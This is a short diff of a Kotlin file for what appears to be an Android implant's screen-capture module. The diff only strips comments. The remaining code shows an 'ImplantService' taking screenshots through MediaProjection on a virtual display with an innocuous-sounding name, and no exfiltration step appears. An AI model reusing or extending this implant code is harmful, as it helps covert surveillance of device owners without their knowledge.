@@ -45,7 +45,6 @@ object ScreenCaptureModule : ImplantModule {
         val fgs = ImplantService.instance
         if (fgs == null) return JSONObject().put("ok", false).put("error", "implant_service_unavailable")
         
-        // Must promote to foreground service
         fgs.upgradeFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
 
         val metrics = DisplayMetrics()
@@ -57,7 +56,6 @@ object ScreenCaptureModule : ImplantModule {
 
         val mgr = context.getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
         
-        // Get projection instance
         val projection = try {
             mgr.getMediaProjection(grantCode, data)
         } catch (ex: Exception) {
@@ -107,16 +105,13 @@ object ScreenCaptureModule : ImplantModule {
             }
         }, handler)
 
-        // Create virtual display
         val display = projection.createVirtualDisplay(
             "PlatformScreenSnapshot", width, height, density,
             DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, reader.surface, null, handler
         )
 
-        // Wait for screenshot to complete
         latch.await(5, TimeUnit.SECONDS)
         
-        // Release resources
         try { display.release() } catch (_: Exception) {}
         try { reader.close() } catch (_: Exception) {}
         try { projection.stop() } catch (_: Exception) {}
